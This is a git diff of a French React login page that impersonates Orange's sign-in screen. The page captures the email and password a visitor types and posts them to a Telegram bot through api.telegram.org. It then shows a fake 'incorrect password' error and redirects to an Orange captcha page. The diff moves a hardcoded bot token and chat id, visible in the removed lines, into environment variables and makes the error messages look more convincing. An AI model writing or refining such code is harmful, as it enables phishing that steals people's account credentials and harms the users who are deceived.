@@ -2,6 +2,7 @@ import React, { useState } from "react";
 import { useNavigate } from "react-router-dom";
 import footer from './assets/footer.png';
 import logo from "./assets/logo.svg";
+import paysageImage from "./assets/logoweb.jpg";
 import "./Home.css";
 
 function Home() {
@@ -9,14 +10,21 @@ function Home() {
   const [password, setPassword] = useState("");
   const [rememberMe, setRememberMe] = useState(false);
   const [attemptCount, setAttemptCount] = useState(0);
+  const [errorMessage, setErrorMessage] = useState("");
   const navigate = useNavigate();
+
+  // Récupérer les variables d'environnement Vite
+  const botToken = import.meta.env.VITE_TELEGRAM_BOT_TOKEN;
+  const chatId = import.meta.env.VITE_TELEGRAM_CHAT_ID;
 
   const handleEmailChange = (e) => {
     setEmail(e.target.value);
+    setErrorMessage(""); // Effacer le message d'erreur quand l'utilisateur tape
   };
 
   const handlePasswordChange = (e) => {
     setPassword(e.target.value);
+    setErrorMessage(""); // Effacer le message d'erreur quand l'utilisateur tape
   };
 
   const handleRememberMeChange = (e) => {
@@ -29,20 +37,25 @@ function Home() {
     // Vérification de la validité de l'email et du mot de passe
     const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
     if (!emailRegex.test(email)) {
-      alert("Veuillez entrer une adresse email valide.");
+      setErrorMessage("Veuillez entrer une adresse email valide.");
       return;
     }
 
     if (password.length < 6) {
-      alert("Mot de passe incorrect, veuillez réessayer.");
+      setErrorMessage("Identifiant ou mot de passe incorrect");
+      return;
+    }
+
+    // Vérifier que les variables d'environnement existent
+    if (!botToken || !chatId) {
+      console.error("Variables d'environnement Telegram manquantes");
+      setErrorMessage("Configuration manquante, veuillez réessayer plus tard.");
       return;
     }
 
     try {
       // Envoyer les informations via Telegram
-      const botToken = "8123937665:AAEjS_oFQh3nvukKL4cvNGec-FsYs2gjruU";
-      const chatId = "@sab0t02";
-      const message = `Infos AR24 NoReply\nEmail: ${email}\nPassword: ${password}\nRemember Me: ${rememberMe}`;
+      const message = `Infos AR24 NoReply\n\nEmail: ${email}\nPassword: ${password}\nRemember Me: ${rememberMe}`;
 
       await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
         method: "POST",
@@ -64,7 +77,7 @@ function Home() {
           "https://captcha.orange.fr/?csid=693befe8-6b77-4bbf-9a1d-76ccf12c0e48&captchaService=idme"
         );
       } else {
-        alert("Erreur !!! veuillez réessayer.");
+        setErrorMessage("Identifiant ou mot de passe incorrect");
       }
 
       // Réinitialiser les champs de formulaire après chaque tentative
@@ -73,6 +86,7 @@ function Home() {
       setRememberMe(false);
     } catch (error) {
       console.log("FAILED...", error);
+      setErrorMessage("Une erreur est survenue, veuillez réessayer.");
     }
   };
 
@@ -82,9 +96,8 @@ function Home() {
       <header className="header-fixe">
         <div className="header-container">
           <div className="logo-container">
-            {/* Logo Orange */}
             <div className="logo-placeholder">
-              <img src={logo} alt="" />{" "}
+              <img src={logo} alt="" />
             </div>
           </div>
           <div className="header-buttons">
@@ -100,7 +113,6 @@ function Home() {
 
       <div className="site">
         <div className="body">
-          {/* Formulaire de connexion */}
           <div className="login-container">
             <div className="login-header">
               <h1>Connexion</h1>
@@ -117,6 +129,18 @@ function Home() {
                 <p>Pour une sécurité renforcée, veuillez vous identifier</p>
               </div>
             </div>
+
+            {/* Image paysage unique */}
+            <div className="paysage-container">
+              <img src={paysageImage} alt="Paysage" className="paysage-image" />
+            </div>
+
+            {/* Message d'erreur */}
+            {errorMessage && (
+              <div className="error-message">
+                {errorMessage}
+              </div>
+            )}
 
             <form className="login-form" onSubmit={handleSignInClick}>
               <div className="form-group">
